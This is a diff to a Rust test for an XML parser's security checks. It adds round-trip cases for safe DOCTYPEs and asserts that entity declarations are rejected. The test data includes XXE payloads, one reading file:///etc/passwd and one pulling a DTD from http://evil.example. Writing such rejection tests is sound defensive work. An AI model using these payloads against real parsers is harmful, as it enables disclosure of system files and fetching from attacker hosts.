@@ -221,12 +221,31 @@ fn lossless_roundtrip_real_world_xml_bom_crlf_pis_cdata_comments_entities() {
 
 #[test]
 fn security_and_w3c_xml_well_formedness_rejections() {
+    // Safe non-expanding DOCTYPE declarations round-trip losslessly.
+    for safe_doctype in [
+        "<!DOCTYPE html><html/>",
+        "<?xml version=\"1.0\"?>\n<!DOCTYPE note SYSTEM \"note.dtd\">\n<note><to>Ada</to></note>\n",
+        "<!DOCTYPE root [ <!ELEMENT root (#PCDATA)> <!ATTLIST root id ID #IMPLIED> ]><root>ok</root>",
+    ] {
+        assert_noop_roundtrip(safe_doctype.as_bytes(), FormatId::Xml);
+    }
+
+    // Entity declarations and parameter-entity references return explicit ForbiddenXmlEntity.
+    for xxe in [
+        "<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><a/>",
+        "<!DOCTYPE foo [<!ENTITY % pe SYSTEM \"http://evil.example/a.dtd\"> %pe;]><a/>",
+        "<!DOCTYPE foo [%pe;]><a/>",
+    ] {
+        let err = EditSession::parse(xxe.as_bytes(), FormatId::Xml).unwrap_err();
+        assert_eq!(err, EditError::ForbiddenXmlEntity, "for {xxe:?}");
+        assert!(
+            err.to_string().contains("entity declarations are forbidden"),
+            "{err}"
+        );
+    }
+
     for &(name, src) in &[
-        (
-            "doctype_xxe",
-            "<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><a/>",
-        ),
-        ("doctype_simple", "<!DOCTYPE html><html/>"),
+        ("doctype_duplicate", "<!DOCTYPE a><!DOCTYPE b><a/>"),
         ("entity_decl", "<!ENTITY a \"b\"><root/>"),
         ("doctype_inside_elem", "<root><!DOCTYPE x></root>"),
         ("mismatched_tags", "<a><b></a></b>"),
